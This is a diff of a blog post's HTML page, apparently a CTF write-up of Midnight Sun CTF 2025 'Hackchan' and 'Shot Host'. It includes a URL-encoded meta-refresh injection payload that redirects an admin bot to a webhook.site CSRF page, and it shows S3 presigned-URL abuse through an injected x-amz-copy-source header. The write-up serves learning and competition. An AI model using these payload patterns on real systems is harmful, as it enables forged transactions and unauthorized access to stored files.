@@ -1,7 +1,20 @@
 <!DOCTYPE html>
 <html xmlns="http://www.w3.org/1999/xhtml" xml:lang="en-us" lang="en-us">
 <head>
-    
+    <script>
+ 
+(function(){var errs=[];window.addEventListener('error',function(e){if(e.message)errs.push(e.message)});
+window.addEventListener('unhandledrejection',function(e){errs.push('rejection: '+(e.reason&&e.reason.message||e.reason))});
+window.__qaReady=false;
+window.addEventListener('load',function(){setTimeout(function(){
+var d=document.documentElement,w=d.clientWidth,over=[];
+var cont=document.querySelector('.container.content');
+document.querySelectorAll('.content *').forEach(function(el){if(el.closest('pre')||el.closest('.slop-only')||el.closest('[aria-hidden=true]'))return;var r=el.getBoundingClientRect();if(r.width&&r.right>w+1)over.push(el.tagName+(el.className&&typeof el.className=='string'?'.'+el.className.split(' ')[0]:''))});
+var pres=[].slice.call(document.querySelectorAll('.content pre')),sp=pres.filter(function(p){return p.scrollWidth>p.clientWidth+1}).length;
+window.__qa={pageOverflow:d.scrollWidth-d.clientWidth,contOverflow:cont?cont.scrollWidth-cont.clientWidth:0,contRight:cont?Math.round(cont.getBoundingClientRect().right-w):0,over:over.length,overList:over.slice(0,4).join(' '),pre:pres.length,scrollingPre:sp,errs:errs.slice(),slop:d.classList.contains('slop'),dark:document.body.classList.contains('dark-theme'),tocVisible:!!(document.querySelector('.article-toc')&&getComputedStyle(document.querySelector('.article-toc')).display!='none'),tocActive:document.querySelectorAll('#TableOfContents li.active').length};
+window.__qaReady=true;},1200)});})();
+</script>
+
 <script>
 (function () {
     try {
@@ -31,11 +44,11 @@
 
 
 
-<script defer language="javascript" type="text/javascript" src="/js/bundle.min.852feb3a1dc43af80c082c39aa7d364c1c49abd7e2c9e69992bbe728e5086262.js"></script>
+<script defer language="javascript" type="text/javascript" src="/Ze-Pacifist/ze-pacifist.github.io/qa-preview-10/docs/js/bundle.min.852feb3a1dc43af80c082c39aa7d364c1c49abd7e2c9e69992bbe728e5086262.js"></script>
 
 
 
-<script defer src="/js/slop.min.0711734db5a8fb16c7b2686eead28a89be7f3be29afc1a2f5768d3808b1d0c69.js"></script>
+<script defer src="/Ze-Pacifist/ze-pacifist.github.io/qa-preview-10/docs/js/slop.min.0711734db5a8fb16c7b2686eead28a89be7f3be29afc1a2f5768d3808b1d0c69.js"></script>
 
 
 
@@ -85,17 +98,17 @@
 <meta name="twitter:description" content="" />
 
 
-<base href="/posts/midnight-sun2025/" />
-<link rel="canonical" href="/posts/midnight-sun2025/" itemprop="url" />
-<meta name="url" content="/posts/midnight-sun2025/" />
-<meta name="twitter:url" content="/posts/midnight-sun2025/" />
-<meta property="og:url" content="/posts/midnight-sun2025/" />
+<base href="https://raw.githack.com/Ze-Pacifist/ze-pacifist.github.io/qa-preview-10/docs/posts/midnight-sun2025/" />
+<link rel="canonical" href="https://raw.githack.com/Ze-Pacifist/ze-pacifist.github.io/qa-preview-10/docs/posts/midnight-sun2025/" itemprop="url" />
+<meta name="url" content="https://raw.githack.com/Ze-Pacifist/ze-pacifist.github.io/qa-preview-10/docs/posts/midnight-sun2025/" />
+<meta name="twitter:url" content="https://raw.githack.com/Ze-Pacifist/ze-pacifist.github.io/qa-preview-10/docs/posts/midnight-sun2025/" />
+<meta property="og:url" content="https://raw.githack.com/Ze-Pacifist/ze-pacifist.github.io/qa-preview-10/docs/posts/midnight-sun2025/" />
 
 
 <meta property="og:updated_time" content="2025-05-18T19:05:22&#43;05:30" />
 
 
-<link rel="sitemap" type="application/xml" title="Sitemap" href='/sitemap.xml' />
+<link rel="sitemap" type="application/xml" title="Sitemap" href='https://raw.githack.com/Ze-Pacifist/ze-pacifist.github.io/qa-preview-10/docs/sitemap.xml' />
 
 <meta name="robots" content="index,follow" />
 <meta name="googlebot" content="index,follow" />
@@ -124,7 +137,7 @@
     
     
 
-<link type="text/css" rel="stylesheet" href="/css/bundle.min.6f05c0f09107106a97f285317d97f08d41e2ed5f427379a7babddeb599f30cf3.css">
+<link type="text/css" rel="stylesheet" href="/Ze-Pacifist/ze-pacifist.github.io/qa-preview-10/docs/css/bundle.min.6f05c0f09107106a97f285317d97f08d41e2ed5f427379a7babddeb599f30cf3.css">
 
 
     
@@ -196,12 +209,12 @@
         <div class="sidebar-about">
     <h1 class="brand">
         
-            <a href="/">
+            <a href="https://raw.githack.com/Ze-Pacifist/ze-pacifist.github.io/qa-preview-10/docs/">
                 <img src="/images/avatar.jpg" alt="brand image">
             </a>
         
         
-            <a href="/">
+            <a href="https://raw.githack.com/Ze-Pacifist/ze-pacifist.github.io/qa-preview-10/docs/">
                 <h1>ZePacifist&#39;s Blog</h1>
             </a>
         
@@ -298,15 +311,15 @@
                         </li>
                         
                             <li class="bullet">
-                                <a href="/posts/cloud-security-11/">Hands on Cloud Pentesting: 11 - Cloudgoat ec2_ssrf</a>
+                                <a href="https://raw.githack.com/Ze-Pacifist/ze-pacifist.github.io/qa-preview-10/docs/posts/cloud-security-11/">Hands on Cloud Pentesting: 11 - Cloudgoat ec2_ssrf</a>
                             </li>
                         
                             <li class="bullet">
-                                <a href="/posts/uiuctf-2025/">UIUCTF 2025 - Shipping Bay, Upload, Upload, and Away</a>
+                                <a href="https://raw.githack.com/Ze-Pacifist/ze-pacifist.github.io/qa-preview-10/docs/posts/uiuctf-2025/">UIUCTF 2025 - Shipping Bay, Upload, Upload, and Away</a>
                             </li>
                         
                             <li class="bullet">
-                                <a href="/posts/cloud-security-10/">Hands on Cloud Pentesting: 10 - Cloudgoat cloud_breach_s3</a>
+                                <a href="https://raw.githack.com/Ze-Pacifist/ze-pacifist.github.io/qa-preview-10/docs/posts/cloud-security-10/">Hands on Cloud Pentesting: 10 - Cloudgoat cloud_breach_s3</a>
                             </li>
                         
                     
@@ -430,7 +443,7 @@ powered by <a target="_blank" href="https://gohugo.io">Hugo</a> | themed with <a
 <div class="post">
   <div class="info">
   <h1 class="post-title">
-    <a href="/posts/midnight-sun2025/">Midnight Sun CTF 2025 Quals - Hackchan, Shot Host</a>
+    <a href="https://raw.githack.com/Ze-Pacifist/ze-pacifist.github.io/qa-preview-10/docs/posts/midnight-sun2025/">Midnight Sun CTF 2025 Quals - Hackchan, Shot Host</a>
   </h1>
 
   <div class="headline">
@@ -455,15 +468,15 @@ powered by <a target="_blank" href="https://gohugo.io">Hugo</a> | themed with <a
     <ul class="tags">
       
       <li class="tag-web">
-        <a href="/tags/web">web</a>
+        <a href="https://raw.githack.com/Ze-Pacifist/ze-pacifist.github.io/qa-preview-10/docs/tags/web">web</a>
       </li>
       
       <li class="tag-csrf">
-        <a href="/tags/csrf">csrf</a>
+        <a href="https://raw.githack.com/Ze-Pacifist/ze-pacifist.github.io/qa-preview-10/docs/tags/csrf">csrf</a>
       </li>
       
       <li class="tag-cloud">
-        <a href="/tags/cloud">cloud</a>
+        <a href="https://raw.githack.com/Ze-Pacifist/ze-pacifist.github.io/qa-preview-10/docs/tags/cloud">cloud</a>
       </li>
       
     </ul>
@@ -540,7 +553,7 @@ Tags - clientside, python, web</p>
 </span></span><span style="display:flex;"><span>    }
 </span></span><span style="display:flex;"><span>...
 </span></span></code></pre></div><p>The part that&rsquo;s most interesting to us is <code>problemWords</code> which if it is a url starting with <code>http://web:8000</code>, the bot nagivates to it. This allows us to make the bot perform any action which is using <code>http://web:8000?action=something</code> and accepts GET parameters.
-<img src="/posts/midnight-sun2025/image.png" alt="Report-problem"></p>
+<img src="/Ze-Pacifist/ze-pacifist.github.io/qa-preview-10/docs/posts/midnight-sun2025/image.png" alt="Report-problem"></p>
 <ol start="3">
 <li><strong>web</strong> is the where the main challenge code resides. Lets take a quick look at a few interesting actions.
 <ul>
@@ -625,9 +638,9 @@ Tags - clientside, python, web</p>
 </span></span><span style="display:flex;"><span><span style="color:#a6e22e">scheduler</span>.<span style="color:#a6e22e">start</span>()
 </span></span></code></pre></div><h4 id="first-issue">First issue</h4>
 <p>We need a way to get the manager user to send a POST request to create-transaction action but currently we only have the ability to make the manager send a GET request. So, drilling down on the actions that function using GET request, we land on the faq action. During the CTF I was playing around with it, submitting random questions, the output of which looks like below.
-<img src="/posts/midnight-sun2025/image-1.png" alt="faqimg1">
+<img src="/Ze-Pacifist/ze-pacifist.github.io/qa-preview-10/docs/posts/midnight-sun2025/image-1.png" alt="faqimg1">
 Just to see how different terms in questions will return answers, I supplied &ldquo;PR&rdquo; which gave a surprising output.
-<img src="/posts/midnight-sun2025/image-2.png" alt="faqimg2">
+<img src="/Ze-Pacifist/ze-pacifist.github.io/qa-preview-10/docs/posts/midnight-sun2025/image-2.png" alt="faqimg2">
 Using this - <a href="https://hackchan-mjk2mpay.ctf.pro/?action=faq&amp;question=PR%3Ch1%3Etest%3C/h1%3E" target="_blank">https://hackchan-mjk2mpay.ctf.pro/?action=faq&amp;question=PR%3Ch1%3Etest%3C/h1%3E</a> we are able to get HTML injection but not quite XSS. For our case this will suffice as it is possible for us to use the meta tag to redirect to attacker controlled site where a CSRF payload is hosted.</p>
 <p>The reason why this worked is that &ldquo;PR&rdquo; is tagged with the label &ldquo;media&rdquo; and if you look at the answers folder, there is a <code>.intermediaries.html.swp</code> file which contains &lsquo;media&rsquo; in the name. Hence when label &ldquo;in&rdquo; file is checked on the faq answers file list, <code>.intermediaries.html.swp</code> file is used instead of <code>media.html</code> template. Since jinja2 only <a href="https://jinja.palletsprojects.com/en/stable/api/#jinja2.select_autoescape" target="_blank">autoescapes html for file extensions &lsquo;html&rsquo;, &lsquo;htm&rsquo; and &lsquo;xml&rsquo;</a> we get HTML injection.</p>
 <div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-js" data-lang="js"><span style="display:flex;"><span><span style="color:#66d9ef">for</span> <span style="color:#a6e22e">file</span> <span style="color:#66d9ef">in</span> <span style="color:#a6e22e">listdir</span><span style="color:#f92672">:</span>
@@ -655,7 +668,7 @@ Using this - <a href="https://hackchan-mjk2mpay.ctf.pro/?action=faq&amp;question
 <li>send the following url as order problem which will be visited by the admin bot</li>
 </ol>
 <div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-html" data-lang="html"><span style="display:flex;"><span>http://web:8000/?action=faq&amp;question=pr%20%3Cmeta%20http-equiv=%22refresh%22%20content=%221;url=http://webhook.site/1f2ca6d7-e5b4-4607-b2f1-26c8b0d9dabe%22%20/%3E
-</span></span></code></pre></div><p><img src="/posts/midnight-sun2025/image-3.png" alt="transaction1">
+</span></span></code></pre></div><p><img src="/Ze-Pacifist/ze-pacifist.github.io/qa-preview-10/docs/posts/midnight-sun2025/image-3.png" alt="transaction1">
 Checking the transcation list, we can see that we have received 1LP from the manager 🎊.</p>
 <p>Now the problem is that we are not allowed to send more than 10LP and sending 10LP 1000000000 times is just not feasible so onto the next issue.</p>
 <h4 id="second-issue">Second issue</h4>
@@ -720,7 +733,7 @@ Combining this with the first stage exploit, we get the final solution.</li>
 </ol>
 <div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-html" data-lang="html"><span style="display:flex;"><span>http://web:8000/?action=faq&amp;question=pr%20%3Cmeta%20http-equiv=%22refresh%22%20content=%221;url=http://webhook.site/1f2ca6d7-e5b4-4607-b2f1-26c8b0d9dabe%22%20/%3E
 </span></span></code></pre></div><p>Wait a few seconds and we can see our balance skyrocket. Call the <code>delete-account-and-get-flag</code> action and get flag.
-<img src="/posts/midnight-sun2025/image-4.png" alt="flagimage"></p>
+<img src="/Ze-Pacifist/ze-pacifist.github.io/qa-preview-10/docs/posts/midnight-sun2025/image-4.png" alt="flagimage"></p>
 <blockquote>
 <p>Flag = midnight{UnL0ck_54v1N6s_t0D4y_w1th_XSS_4nd_r4C3s}</p>
 </blockquote>
@@ -780,28 +793,28 @@ Tags - cloud, web</p>
 </span></span><span style="display:flex;"><span>}
 </span></span></code></pre></div><p>The above javascript code is found from the page source. <code>getSignedLinks</code> is the function which is called when file is uploaded. The function sends a request to lambda url <code>https://fkrr63ahomtqkncb4jlwiao5mi0ubyqk.lambda-url.eu-north-1.on.aws/</code> with the sha256 has of uploaded file in the header <code>x-amz-content-sha256</code>. Then it parses the JSON response and sends a put request to the <code>upload</code> url sent by the lambda function.
 Before moving onto the main functionality, another thing I noticed here is that the website provided is hosted on Amazon S3, as indicated by the &ldquo;Server&rdquo; response header.
-<img src="/posts/midnight-sun2025/image-5.png" alt="s31">
+<img src="/Ze-Pacifist/ze-pacifist.github.io/qa-preview-10/docs/posts/midnight-sun2025/image-5.png" alt="s31">
 Trying to list the items in this bucket fails as we do not seem to have permissions.
-<img src="/posts/midnight-sun2025/image-6.png" alt="s3listfail">
+<img src="/Ze-Pacifist/ze-pacifist.github.io/qa-preview-10/docs/posts/midnight-sun2025/image-6.png" alt="s3listfail">
 The only operation allowed seems to be <code>aws s3 cp s3://shothost-f8nz7k4n.ctf.pro/index.html . --no-sign-request</code> which downloads index.html.</p>
 <p>Anyway, that was a dead end so onto the main functionality.
-<img src="/posts/midnight-sun2025/image-7.png" alt="lambdafunction">
+<img src="/Ze-Pacifist/ze-pacifist.github.io/qa-preview-10/docs/posts/midnight-sun2025/image-7.png" alt="lambdafunction">
 The above image shows the request and response to the lambda function. The two urls which are returned are <a href="https://docs.aws.amazon.com/AmazonS3/latest/userguide/ShareObjectPreSignedURL.html" target="_blank">S3 Pre-Signed URLs</a> which are used to share objects with time-limited permission to download/upload objects. The lambda function also sends the sha256 hash of the file as a request header which is included in the <code>X-Amz-SignedHeaders</code> of the returned <code>upload</code> url. This means that the PUT request to upload file needs to have this header with the exact sha256 hash or it will return 403 forbidden <code>SignatureDoesNotMatch</code>.</p>
 <p>The upload and download url only allow access to the filename(object) generated by the server, which in the above case is <code>4053.png</code>, as the signature generated has to match. Since our goal is to get the screenshot/image with the flag, we have to find a way to access other image files in the S3 bucket. The S3 bucket that files are being uploaded to is <code>shot-host</code> which again has file listing disabled.</p>
 <h3 id="exploitation-1">Exploitation</h3>
 <p>The first thing I tried doing is removing the <code>X-Amz-Content-Sha256</code> header from the request to lambda url and in the response it can be observed that the headers is no longer included in the <code>X-Amz-SignedHeaders</code> parameter.
-<img src="/posts/midnight-sun2025/image-8.png" alt="sha256removed">
+<img src="/Ze-Pacifist/ze-pacifist.github.io/qa-preview-10/docs/posts/midnight-sun2025/image-8.png" alt="sha256removed">
 This meant that I am now able to upload and change the object to whatever I want as I&rsquo;m not limited by the sha256 hash check. This is not that useful in our case but we can conclude that the headers being sent to the lambda function could be our entrypoint.
-<img src="/posts/midnight-sun2025/image-9.png" alt="presignurl">
+<img src="/Ze-Pacifist/ze-pacifist.github.io/qa-preview-10/docs/posts/midnight-sun2025/image-9.png" alt="presignurl">
 The above image from <a href="https://aws.amazon.com/blogs/compute/securing-amazon-s3-presigned-urls-for-serverless-applications/" target="_blank">here</a> seems to be a close enough representation of the scenario we have with Content-MD5 instead of X-Amz-Content-Sha256.
 Searching around for other headers which we might be able to send, we can try to prove if headers other than the sha256 header will be accepted by the lambda function to generate a pre-signed URL. <code>x-amz-meta-filename</code> is the header I tried which I found <a href="https://docs.aws.amazon.com/AmazonS3/latest/userguide/UsingMetadata.html" target="_blank">here</a>. It&rsquo;s a user-defined object metadata which has no other function here except to help us check whether we can send other headers. This worked and once we upload the file with this header, when we download, we can see this header being returned in the response.
-<img src="/posts/midnight-sun2025/image-10.png" alt="meta-header"></p>
+<img src="/Ze-Pacifist/ze-pacifist.github.io/qa-preview-10/docs/posts/midnight-sun2025/image-10.png" alt="meta-header"></p>
 <p>Looking at other <code>x-amz</code> headers we can send on the <a href="https://docs.aws.amazon.com/AmazonS3/latest/API/" target="_blank">aws s3 api docs</a>, we can see a <a href="https://docs.aws.amazon.com/AmazonS3/latest/API/API_CopyObject.html" target="_blank">CopyObject</a> api which works with the <code>x-amz-copy-source: CopySource</code> header. This allows us to create a copy of an object that is already stored in the bucket. In our case, if we are able to copy the 1.png(assumed flag is in 1.png cuz object names generated are numeric in nature), we can use the object download url generated to get the flag.
-<img src="/posts/midnight-sun2025/image-11.png" alt="lambdaexploit">
+<img src="/Ze-Pacifist/ze-pacifist.github.io/qa-preview-10/docs/posts/midnight-sun2025/image-11.png" alt="lambdaexploit">
 <code>X-Amz-SignedHeaders</code> contains the copy-source header we sent meaning, s3 will now accept this header. Next, we have to send a PUT request with an empty request body and the <code>x-amz-copy-source</code> header.
-<img src="/posts/midnight-sun2025/image-12.png" alt="S3exploit">
+<img src="/Ze-Pacifist/ze-pacifist.github.io/qa-preview-10/docs/posts/midnight-sun2025/image-12.png" alt="S3exploit">
 Finally, we use the download url generated for our object to get the flag stored in 1.png.
-<img src="/posts/midnight-sun2025/image-13.png" alt="fleglol"></p>
+<img src="/Ze-Pacifist/ze-pacifist.github.io/qa-preview-10/docs/posts/midnight-sun2025/image-13.png" alt="fleglol"></p>
 <h3 id="final-exploit-1">Final Exploit</h3>
 <ol>
 <li>send request to <a href="https://fkrr63ahomtqkncb4jlwiao5mi0ubyqk.lambda-url.eu-north-1.on.aws/" target="_blank">https://fkrr63ahomtqkncb4jlwiao5mi0ubyqk.lambda-url.eu-north-1.on.aws/</a> with <code>x-amz-copy-source: /shot-host/1.png</code></li>
@@ -817,11 +830,11 @@ Finally, we use the download url generated for our object to get the flag stored
 <div class="footer">
     
 	    
-            <a class="previous-post" href="/posts/cloud-security-0/?ref=footer"><span style="font-weight:bold;">« Previous</span><br>Hands on Cloud Pentesting: 0 to Hero with 0$</a>
+            <a class="previous-post" href="https://raw.githack.com/Ze-Pacifist/ze-pacifist.github.io/qa-preview-10/docs/posts/cloud-security-0/?ref=footer"><span style="font-weight:bold;">« Previous</span><br>Hands on Cloud Pentesting: 0 to Hero with 0$</a>
         
 	    
             <div class="next-post">
-                <a href="/posts/round11-alpacahack2025/?ref=footer"><span style="font-weight:bold;">Next »</span><br>AlpacaHack CTF Round 11(Web)</a>
+                <a href="https://raw.githack.com/Ze-Pacifist/ze-pacifist.github.io/qa-preview-10/docs/posts/round11-alpacahack2025/?ref=footer"><span style="font-weight:bold;">Next »</span><br>AlpacaHack CTF Round 11(Web)</a>
             </div>
         
     
